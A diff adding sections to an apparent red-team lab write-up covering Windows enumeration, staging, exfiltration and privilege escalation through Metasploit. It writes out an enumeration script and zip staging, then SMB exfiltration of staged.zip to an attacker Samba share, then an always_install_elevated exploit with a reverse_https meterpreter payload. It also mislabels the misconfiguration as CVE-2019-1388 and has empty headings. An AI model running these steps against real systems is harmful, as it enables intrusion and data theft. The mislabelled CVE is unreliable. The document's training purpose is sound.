@@ -127,32 +127,157 @@ Connection | Shows C2 and target info: `LHOST:LPORT → target IP:ephemeral port
 ## Custom Script Deployment
 Copy this script into notepad then save it as `EnumScript.ps1`
 ```
-whoami /all > C:\temp\01_user_groups_privileges.txt 2>&1
+whoami /all > C:\temp\enum_out\01_user_groups_privileges.txt 2>&1
 
-tasklist > C:\temp\02_running_processes.txt 2>&1
+tasklist > C:\temp\enum_out\02_running_processes.txt 2>&1
 
-netstat -ano > C:\temp\03_network_connections.txt 2>&1
+netstat -ano > C:\temp\enum_out\03_network_connections.txt 2>&1
 
-sc.exe query > C:\temp\04_running_services.txt 2>&1
+sc.exe query > C:\temp\enum_out\04_running_services.txt 2>&1
 
-net.exe user > C:\temp\05_local_users.txt 2>&1
+net.exe user > C:\temp\enum_out\05_local_users.txt 2>&1
 
-net.exe localgroup > C:\temp\06_local_groups.txt 2>&1
+net.exe localgroup > C:\temp\enum_out\06_local_groups.txt 2>&1
 
-net.exe localgroup Administrators > C:\temp\07_administrators.txt 2>&1
+net.exe localgroup Administrators > C:\temp\enum_out\07_administrators.txt 2>&1
 
-ipconfig /all > C:\temp\08_network_configuration.txt 2>&1
+ipconfig /all > C:\temp\enum_out\08_network_configuration.txt 2>&1
 
-netsh advfirewall show allprofiles > C:\temp\09_firewall_policies.txt 2>&1
+netsh advfirewall show allprofiles > C:\temp\enum_out\09_firewall_policies.txt 2>&1
 
-arp -a > C:\temp\10_arp_table.txt 2>&1
+arp -a > C:\temp\enum_out\10_arp_table.txt 2>&1
 
-net.exe session > C:\temp\11_smb_sessions.txt 2>&1
+net.exe session > C:\temp\enum_out\11_smb_sessions.txt 2>&1
 
-systeminfo > C:\temp\12_system_information.txt 2>&1
+systeminfo > C:\temp\enum_out\12_system_information.txt 2>&1
 ```
 
+On your meterpreter session run:
+`
+shell
+powershell C:\temp\EnumerationScript
+exit
+`
+> Will give you an "Access is denied" error but it still works so ignore it
+
+Output in C:\temp:<br>
+<img width="382" height="258" alt="{CDF4C677-456A-40CD-A0F4-C29E1B36AA3F}" src="https://github.com/user-attachments/assets/12b7e734-01d0-472f-83b5-a7e5e483984d" />
+## Data Consolidation
+### Compress using powershell's Compress-Archive
+```
+shell
+powershell -Command "Compress-Archive -Path C:\temp\enum_out\* -DestinationPath C:\temp\staged.zip -Force"
+exit
+```
+Result:<br>
+<img width="890" height="139" alt="{4EBF37BE-89B0-46B4-A01B-265BE211FF99}" src="https://github.com/user-attachments/assets/1adaffd9-2ecc-420f-b967-6329706c32ee" />
 
 # Phase 3: Non-Standard Exfiltration
+## Method used: SMB file sharing
+### Justification:
+SMB port 445 is constantly active in Windows enterprise environments for file sharing, printer sharing, and domain authentication. A single file copy over SMB looks identical to a user copying a file to a network share, which is completely normal behavior in most organizations.
+### Detection:
+Internal SMB traffic between Windows machines is normal, but SMB connections leaving the network to an external IP (like a Kali C2) should never occur. Firewall rules blocking outbound port 445 to non-internal subnets would have prevented this entirely and alerted on the attempt.
+## Transfer and decompression
+### Set up a SMB share on kali
+```
+sudo apt install samba -y
+
+# Create a shared file 
+mkdir -p /home/champuser/Desktop/smb_exfil
+sudo chmod 777 /home/champuser/Desktop/smb_exfil
+
+# Configure samba
+sudo nano /etc/samba/smb.conf
+```
+
+Add a samba user:
+```
+sudo smbpasswd -a champuser
+```
+
+Add this to the bottom of the file:
+```
+[exfil]
+path = /home/champuser/Desktop/smb_exfil
+browseable = yes
+writable = yes
+guest ok = yes
+create mask = 0777
+```
+Example:<br>
+<img width="342" height="117" alt="{2C4FF290-02DC-466C-AEB6-0BD799379E19}" src="https://github.com/user-attachments/assets/de09403a-9061-4ec8-aaec-fba751229cb3" />
+
+Start samba
+```
+sudo systemctl start smbd nmbd
+```
+
+### In meterpreter
+```
+shell
+net use \\<KALI_IP>\exfil <samba password> /user:champuser
+copy C:\temp\staged.zip \\<KALI_IP>\exfil\staged.zip
+
+# Disconnect when done
+net use \\<KALI_IP>\exfil /delete
+```
+### Verification
+```
+ls -lh /home/champuser/Desktop/smb_exfil/
+```
+Output:<br>
+<img width="491" height="71" alt="{B0A4F876-83B9-454D-B8DE-A4EFB99A5BB9}" src="https://github.com/user-attachments/assets/2120a30b-f819-4f2b-a78d-c6b27f3367af" />
+
+### Decompression
+```
+unzip /home/champuser/Desktop/smb_exfil/staged.zip -d /home/champuser/Desktop/smb_exfil/extracted/
+ls /home/champuser/Desktop/smb_exfil/extracted/
+cat /home/champuser/Desktop/smb_exfil/extracted/
+```
+Output:<br>
+<img width="569" height="340" alt="{8C0048B6-DA0F-469D-B7FD-CD20672AD0EC}" src="https://github.com/user-attachments/assets/84b87161-aa9e-49d5-ae6c-4710d7c87671" />
+
 # Phase 4: Local Privilege Escalation
+## Technical analysis of vulnerability
+### Vulnerability: CVE-2019-1388 / Windows AlwaysInstallElevated
+### Name: Windows Installer Elevation of Privilege — AlwaysInstallElevated Policy Misconfiguration
+### Root Cause
+`AlwaysInstallElevated` is a Windows Group Policy setting stored in two registry keys — `HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer\AlwaysInstallElevated` and `HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer\AlwaysInstallElevated`. When both keys are set to 1, Windows Installer is configured to run all `.msi` packages with SYSTEM privileges regardless of which user initiates the installation.
+
+### Security Control Bypass
+The exploit bypasses privilege restrictions entirely because it abuses a legitimate Windows feature rather than exploiting a bug. Windows Installer (`msiexec.exe`) is a trusted, signed Microsoft binary that legitimately runs with elevated privileges when this policy is set.
+
+## Vulnerability Scanning
+From your active Meterpreter session, use Metasploit’s local exploit suggester:
+```
+use post/multi/recon/local_exploit_suggester
+set SESSION 1
+run
+```
+Output should be a list of potential exploits:<br>
+<img width="510" height="495" alt="{DD935E7F-F576-4F68-BA31-440C61CB674A}" src="https://github.com/user-attachments/assets/30b125af-c098-46a6-b00a-3a4e018206e1" />
+
+## Exploitation
+We will be using the established session from earlier in the lab, check the session id:
+```
+sessions -l
+```
+
+On meterpreter, start an exploit
+```
+use exploit/windows/local/always_install_elevated
+set SESSION [session id]
+set PAYLOAD windows/x64/meterpreter/reverse_https
+set LHOST 10.0.17.39
+set LPORT 15000
+run
+```
+
+## Verification on Target
+## Verification on C2
+## Exfiltrate Volume Shadow Copies
+## Report
+
+
 # Phase 5: Log Analysis and Detection Evasion Review
